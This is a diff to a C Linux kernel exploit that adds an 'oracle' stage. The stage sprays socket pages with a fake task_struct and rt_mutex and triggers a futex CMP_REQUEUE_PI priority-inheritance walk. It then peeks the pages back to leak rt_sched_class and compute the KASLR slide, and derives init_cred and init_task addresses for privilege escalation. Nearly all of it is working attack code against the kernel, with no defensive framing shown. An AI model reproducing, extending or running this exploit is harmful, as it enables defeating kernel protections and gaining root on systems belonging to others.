@@ -33,6 +33,7 @@
  *                    [--peek] [--drain-recheck] [--marker] [--hold]
  */
 #include "x27_ks.h"
+#include "target_x27.h"
 
 #include <fcntl.h>
 #include <signal.h>
@@ -60,6 +61,7 @@ static int g_probe_warm = 0;
 static int g_do_peek = 0;
 static int g_drain_recheck = 0;
 static int g_marker = 0;
+static int g_oracle = 0;
 static int g_hold = 0;
 static int g_leak_cpu_set = 0;
 static int g_prefill = 1024;   /* pre-wave1 dgrams to drain kmalloc-4096 */
@@ -457,7 +459,7 @@ static volatile int g_s3_t_tid, g_s3_t_ready, g_s3_f_started, g_s3_t_waiting;
 static volatile int g_s3_stamped, g_s3_trig_done, g_s3_trig_ret, g_s3_trig_errno;
 static volatile int g_s3_wait_ret, g_s3_wait_errno;
 static uint64_t g_s3_stamp[0x108 / 8] __attribute__((aligned(16)));
-static uint64_t g_s3_lock_addr, g_s3_pc, g_s3_right, g_s3_left;
+static uint64_t g_s3_lock_addr, g_s3_pc, g_s3_right, g_s3_left, g_s3_task;
 static volatile int g_s3_prio = 139;
 static int g_s3_s0 = -1;
 
@@ -480,6 +482,73 @@ static void s3_build_payload(uint8_t *pg, uint64_t S) {
     *(uint64_t *)(pg + RC_MAGIC_OFF + 8) = S;
     *(uint32_t *)(pg + RC_IDX_OFF) = 0xffffffffu;
     s3_put_lock(pg, S, S3_LOCK0, 0, 0);
+}
+
+/* ------------------------------------------------------------------------
+ * Stage 3 oracle (KASLR slide leak, X27 has no DEBUG_SPINLOCK/DEBUG_RT_MUTEXES)
+ *
+ *   The fake lock's owner is a FAKE task_struct P = S + 0x000 inside our own
+ *   dgram page, so the walker never has to know a real task_struct address:
+ *
+ *   rt_mutex_adjust_prio_chain(T, chwalk=0, orig_lock=0, next_lock=OLOCK,
+ *                              orig_waiter=0, top_task=T)
+ *     requeue W (prio := T->prio = 120) into OLOCK waiters with placeholder
+ *     ph->prio = 200 -> W becomes leftmost/top waiter
+ *     owner = OLOCK->owner = P (>1)
+ *       -> get_task_struct(P) (P+0x60 usage 1->2)
+ *       -> _raw_spin_lock(P+0x8f4) (fake pi_lock in S)
+ *       -> waiter(W) == top(W)  => +0x828 branch
+ *          dequeue_prerequeue_top: [ph+0x18]==ph+0x18 (RB_CLEAR_NODE) -> skip
+ *          enqueue W into P->pi_waiters (P+0x900=0 empty -> W+0x18)
+ *          A = pi_waiters.leftmost->task = W->task  (stamped = S + 0x600)
+ *          rt_mutex_setprio(P, A):
+ *            w25 = min(P->normal_prio=120, A->prio=50 [S+0x6a0]) = 50 (RT)
+ *            P->on_rq = 3 (not 0/1/2: skips enqueue path, skips switched_to_rt)
+ *            P->cpu = 0 -> rq0 lock, update_rq_clock
+ *            P->pi_top_task = A; P->sched_class = rt_sched_class (WRITE!);
+ *            P->prio = 50
+ *            old class = P->sched_class before = S+0xC00 (dummy in S);
+ *            [old+0x90] == 0 -> skip switched_from; call
+ *            rt_sched_class->switched_to = switched_to_rt(rq, P) which
+ *            returns immediately because P->on_rq (3) != 1.
+ *          chain: P->pi_blocked_on == 0 -> next_lock = NULL -> unlock & ret 0
+ *   Read page S back with MSG_PEEK: P+0xb0 = rt_sched_class + slide.
+ *   Also leaks W: OLOCK->waiters.rb_leftmost (lock+0x10) and ph->rb_left.
+ * ------------------------------------------------------------------------ */
+#define S3O_OWNER_OFF   0x000u  /* fake task_struct P (rt_mutex owner) */
+#define S3O_A_OFF       0x600u  /* fake pi_task A; A->prio @ A + 0xa0 */
+#define S3O_APRIO       50u     /* 0..99 => rt_sched_class */
+#define S3O_OLOCK_OFF   0xA00u  /* oracle rt_mutex (owner = P) */
+#define S3O_PH_OFF      0x30u   /* ph = OLOCK + 0x30, prio 200 */
+#define S3O_PHPRIO      200u
+#define S3O_OLDCLS_OFF  0xC00u  /* dummy old sched_class; [old+0x90]==0 */
+
+static void s3o_build_payload(uint8_t *pg, uint64_t S) {
+    memset(pg, 0, SPRAY_LEN);
+    *(uint64_t *)(pg + RC_MAGIC_OFF) = RC_MAGIC_VAL;
+    *(uint64_t *)(pg + RC_MAGIC_OFF + 8) = S;
+    *(uint32_t *)(pg + RC_IDX_OFF) = 0xffffffffu;
+    /* fake task P at S+0 */
+    *(uint32_t *)(pg + S3O_OWNER_OFF + X27_TASK_USAGE_OFF) = 1;    /* refcount 1->2->1 */
+    *(uint32_t *)(pg + S3O_OWNER_OFF + X27_TASK_CPU_OFF) = 0;      /* cpu 0 */
+    *(uint32_t *)(pg + S3O_OWNER_OFF + X27_TASK_ON_RQ_OFF) = 3;    /* not 0/1/2 */
+    *(uint32_t *)(pg + S3O_OWNER_OFF + X27_TASK_PRIO_OFF) = 120;   /* old prio */
+    *(uint32_t *)(pg + S3O_OWNER_OFF + X27_TASK_NORMAL_PRIO_OFF) = 120;
+    *(uint64_t *)(pg + S3O_OWNER_OFF + X27_TASK_SCHED_CLASS_OFF) = S + S3O_OLDCLS_OFF;
+    *(uint64_t *)(pg + S3O_OWNER_OFF + X27_TASK_PI_LOCK_OFF) = 0;
+    *(uint64_t *)(pg + S3O_OWNER_OFF + X27_TASK_PI_WAITERS_OFF) = 0;
+    *(uint64_t *)(pg + S3O_OWNER_OFF + X27_TASK_PI_WAITERS_LM_OFF) = 0;
+    *(uint64_t *)(pg + S3O_OWNER_OFF + X27_TASK_PI_TOP_TASK_OFF) = 0;
+    *(uint64_t *)(pg + S3O_OWNER_OFF + X27_TASK_PI_BLOCKED_ON_OFF) = 0;
+    /* A = S+0x600: A->prio (A+0xa0) = 50 */
+    *(uint32_t *)(pg + S3O_A_OFF + X27_TASK_PRIO_OFF) = S3O_APRIO;
+    /* old sched_class dummy: [S+0xC00+0x90] == 0 (memset) */
+    /* oracle lock: owner = P = S, ph->prio = 200 */
+    s3_put_lock(pg, S, S3O_OLOCK_OFF, S + S3O_OWNER_OFF, S3O_PHPRIO);
+    /* ph->pi_tree_entry.__rb_parent_color = &ph->pi_tree_entry (RB_CLEAR_NODE):
+     * chain +0x828 dequeue_prerequeue_top then skips rb_erase_cached. */
+    uint64_t ph = S + S3O_OLOCK_OFF + S3O_PH_OFF;
+    *(uint64_t *)(pg + S3O_OLOCK_OFF + S3O_PH_OFF + 0x18) = ph + 0x18;
 }
 
 static long futex6(uint32_t *uaddr, int op, uint32_t val, void *timeout,
@@ -509,7 +578,7 @@ static void s3_build_stamp(uint64_t lock) {
     w[0] = g_s3_pc;       /* tree.__rb_parent_color */
     w[1] = g_s3_right;    /* tree.rb_right */
     w[2] = g_s3_left;     /* tree.rb_left */
-    w[0x30 / 8] = 0;      /* task */
+    w[0x30 / 8] = g_s3_task; /* task: owner-path pi_task source (A = W->task) */
     w[0x38 / 8] = lock;   /* lock */
     *(uint32_t *)((char *)w + 0x40) = (uint32_t)g_s3_prio;
 }
@@ -595,6 +664,7 @@ static int stage3_marker(uint64_t S) {
     g_s3_pc = S + S3_P_OFF;
     g_s3_right = 0;
     g_s3_left = 0;
+    g_s3_task = 0;
     g_s3_wait = g_s3_target = g_s3_chain = 0;
     g_s3_t_ready = g_s3_f_started = g_s3_t_waiting = 0;
     g_s3_stamped = g_s3_trig_done = 0;
@@ -700,8 +770,153 @@ static int stage3_marker(uint64_t S) {
     return found ? 0 : 3;
 }
 
+/* Trigger the chain with the fake owner inside S; read S back for the
+ * rt_sched_class pointer that rt_mutex_setprio wrote to P+0xb0 (+ W). */
+static int stage3_oracle(uint64_t S) {
+    uint8_t *buf = malloc(SPRAY_LEN);
+    if (!buf) return 1;
+    g_s3_s0 = -1;
+    g_s3_lock_addr = S + S3O_OLOCK_OFF;
+    g_s3_pc = S + S3_P_OFF;
+    g_s3_right = 0;
+    g_s3_left = 0;
+    g_s3_task = S + S3O_A_OFF;
+    g_s3_prio = 139;
+    g_s3_wait = g_s3_target = g_s3_chain = 0;
+    g_s3_t_ready = g_s3_f_started = g_s3_t_waiting = 0;
+    g_s3_stamped = g_s3_trig_done = g_s3_trig_ret = g_s3_trig_errno = 0;
+    g_s3_wait_ret = g_s3_wait_errno = 0;
+    g_s3_t_tid = -1;
+    pin_cpu(1);
+    printf("[s3o] oracle: S=%#llx P=%#llx A=%#llx lock=%#llx ph=%#llx pc=%#llx oldcls=%#llx\n",
+           (unsigned long long)S, (unsigned long long)(S + S3O_OWNER_OFF),
+           (unsigned long long)(S + S3O_A_OFF),
+           (unsigned long long)(S + S3O_OLOCK_OFF),
+           (unsigned long long)(S + S3O_OLOCK_OFF + S3O_PH_OFF),
+           (unsigned long long)(S + S3_P_OFF),
+           (unsigned long long)(S + S3O_OLDCLS_OFF));
+    fflush(stdout);
+    pthread_t th_t, th_f, th_g;
+    pthread_create(&th_t, NULL, s3_waiter_fn, NULL);
+    for (int i = 0; i < 3000 && !__atomic_load_n(&g_s3_t_ready, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    if (!__atomic_load_n(&g_s3_t_ready, __ATOMIC_ACQUIRE)) {
+        printf("[s3o] waiter thread not ready\n");
+        free(buf);
+        return 2;
+    }
+    pthread_create(&th_f, NULL, s3_owner_fn, NULL);
+    for (int i = 0; i < 3000 && !__atomic_load_n(&g_s3_f_started, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    if (!__atomic_load_n(&g_s3_f_started, __ATOMIC_ACQUIRE)) {
+        printf("[s3o] owner thread not started\n");
+        free(buf);
+        return 2;
+    }
+    for (int i = 0; i < 3000 && !__atomic_load_n(&g_s3_t_waiting, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    usleep(20000);
+    pthread_create(&th_g, NULL, s3_trigger_fn, NULL);
+    errno = 0;
+    long rr = futex6(&g_s3_wait, 12 /*CMP_REQUEUE_PI*/ | FUTEX_PRIVATE_FLAG,
+                     1, (void *)1, &g_s3_target, 0);
+    int rre = errno;
+    printf("[s3o] CMP_REQUEUE_PI ret=%ld errno=%d t=%llums\n", rr, rre,
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    for (int i = 0; i < 8000 && !__atomic_load_n(&g_s3_stamped, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    int stamped = __atomic_load_n(&g_s3_stamped, __ATOMIC_ACQUIRE);
+    printf("[s3o] waiter wait_ret=%d wait_errno=%d stamped=%d t_tid=%d t=%llums\n",
+           g_s3_wait_ret, g_s3_wait_errno, stamped, g_s3_t_tid,
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    if (!stamped) {
+        printf("[s3o] stamp timeout -> no trigger (safe)\n");
+        fflush(stdout);
+        free(buf);
+        return 4;
+    }
+    for (int i = 0; i < 1000 && !__atomic_load_n(&g_s3_trig_done, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    printf("[s3o] trigger done=%d ret=%d errno=%d t=%llums\n",
+           __atomic_load_n(&g_s3_trig_done, __ATOMIC_ACQUIRE), g_s3_trig_ret,
+           g_s3_trig_errno, (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    if (!__atomic_load_n(&g_s3_trig_done, __ATOMIC_ACQUIRE)) {
+        printf("[s3o] TRIGGER HANG (S not ours?); exit_group to release G\n");
+        fflush(stdout);
+        usleep(20000);
+        _exit(5);
+    }
+    usleep(30000);
+    int found = 0, bad = 0;
+    for (int pass = 0; pass < 2; pass++) {
+        int ns = pass ? g_spray_socks : g_burst_socks;
+        for (int i = 0; i < ns; i++) {
+            int fd = pass ? g_sv[i][1] : g_bv[i][1];
+            ssize_t n = recv(fd, buf, SPRAY_LEN, MSG_PEEK | MSG_DONTWAIT);
+            if (n != (ssize_t)SPRAY_LEN) continue;
+            uint64_t cls = *(uint64_t *)(buf + S3O_OWNER_OFF + X27_TASK_SCHED_CLASS_OFF);
+            if (!cls) continue;
+            uint32_t idx = *(uint32_t *)(buf + RC_IDX_OFF);
+            uint64_t magic = *(uint64_t *)(buf + RC_MAGIC_OFF);
+            uint64_t magicS = *(uint64_t *)(buf + RC_MAGIC_OFF + 8);
+            uint32_t pr = *(uint32_t *)(buf + S3O_OWNER_OFF + X27_TASK_PRIO_OFF);
+            uint32_t orq = *(uint32_t *)(buf + S3O_OWNER_OFF + X27_TASK_ON_RQ_OFF);
+            uint32_t usg = *(uint32_t *)(buf + S3O_OWNER_OFF + X27_TASK_USAGE_OFF);
+            uint64_t ptop = *(uint64_t *)(buf + S3O_OWNER_OFF + X27_TASK_PI_TOP_TASK_OFF);
+            uint64_t proot = *(uint64_t *)(buf + S3O_OWNER_OFF + X27_TASK_PI_WAITERS_OFF);
+            uint64_t plm = *(uint64_t *)(buf + S3O_OWNER_OFF + X27_TASK_PI_WAITERS_LM_OFF);
+            uint64_t lleft = *(uint64_t *)(buf + S3O_OLOCK_OFF + 0x10);
+            uint64_t phl = *(uint64_t *)(buf + S3O_OLOCK_OFF + S3O_PH_OFF + 0x10);
+            uint64_t phr = *(uint64_t *)(buf + S3O_OLOCK_OFF + S3O_PH_OFF + 0x08);
+            printf("[s3o] HIT %s[%d] idx=%u magic=%#llx/%#llx cls=%#llx prio=%u on_rq=%u usage=%u pi_top=%#llx pi_root=%#llx pi_lm=%#llx lock_lm=%#llx ph_l=%#llx ph_r=%#llx\n",
+                   pass ? "spray" : "burst", i, idx,
+                   (unsigned long long)magic, (unsigned long long)magicS,
+                   (unsigned long long)cls, pr, orq, usg,
+                   (unsigned long long)ptop, (unsigned long long)proot,
+                   (unsigned long long)plm, (unsigned long long)lleft,
+                   (unsigned long long)phl, (unsigned long long)phr);
+            if (cls > 0xFFFFFF8000000000ULL) {
+                uint64_t slide = cls - X27_RT_SCHED_CLASS;
+                int aligned = ((slide & (X27_KASLR_SLIDE_ALIGN - 1)) == 0);
+                printf("[s3o] rt_sched_class=%#llx link=%#llx slide=%#llx 2M=%d\n",
+                       (unsigned long long)cls,
+                       (unsigned long long)X27_RT_SCHED_CLASS,
+                       (unsigned long long)slide, aligned);
+                if (aligned && slide < 0x80000000ULL) {
+                    uint64_t W = lleft ? lleft : phl;
+                    printf("[s3o] SLIDE OK: slide=%#llx (%llu MB) W=%#llx\n"
+                           "[s3o] derived: init_cred=%#llx init_task=%#llx rsc_native_time=%#llx misc_list=%#llx fair_sched_class=%#llx\n",
+                           (unsigned long long)slide,
+                           (unsigned long long)(slide >> 20),
+                           (unsigned long long)W,
+                           (unsigned long long)(X27_INIT_CRED + slide),
+                           (unsigned long long)(X27_INIT_TASK + slide),
+                           (unsigned long long)(X27_RSC_NATIVE_TIME + slide),
+                           (unsigned long long)(X27_MISC_LIST + slide),
+                           (unsigned long long)(X27_FAIR_SCHED_CLASS + slide));
+                    found = 2;
+                } else if (!found) {
+                    found = 1;
+                }
+            } else if (!found) {
+                found = 1;
+            }
+            bad++;
+        }
+    }
+    printf("[s3o] oracle scan done found=%d hits=%d t=%llums\n", found, bad,
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    free(buf);
+    return found ? 0 : 3;
+}
+
 static void build_payload(uint8_t *pg, uint64_t S) {
     if (g_marker) { s3_build_payload(pg, S); return; }
+    if (g_oracle) { s3o_build_payload(pg, S); return; }
     memset(pg, 0, SPRAY_LEN);
     *(uint64_t *)(pg + RC_MAGIC_OFF) = RC_MAGIC_VAL;
     *(uint64_t *)(pg + RC_MAGIC_OFF + 8) = S;
@@ -869,6 +1084,7 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--peek")) g_do_peek = 1;
         else if (!strcmp(argv[i], "--drain-recheck")) g_drain_recheck = 1;
         else if (!strcmp(argv[i], "--marker")) g_marker = 1;
+        else if (!strcmp(argv[i], "--oracle")) g_oracle = 1;
         else if (!strcmp(argv[i], "--prefill") && i + 1 < argc) g_prefill = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--topup") && i + 1 < argc) g_topup = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--hold")) g_hold = 1;
@@ -876,7 +1092,7 @@ int main(int argc, char **argv) {
             printf("usage: %s [--pre-slabs N] [--post-slabs N] [--burst-socks N]"
                    " [--spray-socks N] [--probe] [--no-spray] [--threads N]"
                    " [--scan N] [--repeats N] [--leak-cpu N] [--parent-cpu N]"
-                   " [--prefill N] [--topup N] [--marker] [--hold]\n", argv[0]);
+                   " [--prefill N] [--topup N] [--marker] [--oracle] [--hold]\n", argv[0]);
             return 2;
         }
     }
@@ -1111,6 +1327,18 @@ int main(int argc, char **argv) {
     }
 
     /* ---- 7a2. stage 3 marker: stamp/trigger walk -> kernel write into S --- */
+    if (g_oracle) {
+        int rc = stage3_oracle(S);
+        printf("[s3o] oracle rc=%d t=%llums\n", rc,
+               (unsigned long long)(now_ms() - g_t0));
+        fflush(stdout);
+        if (g_hold) {
+            printf("[s3o] holding (pause); reboot to recover\n");
+            fflush(stdout);
+            for (;;) pause();
+        }
+        return rc;
+    }
     if (g_marker) {
         int rc = stage3_marker(S);
         printf("[s3] marker rc=%d t=%llums\n", rc,
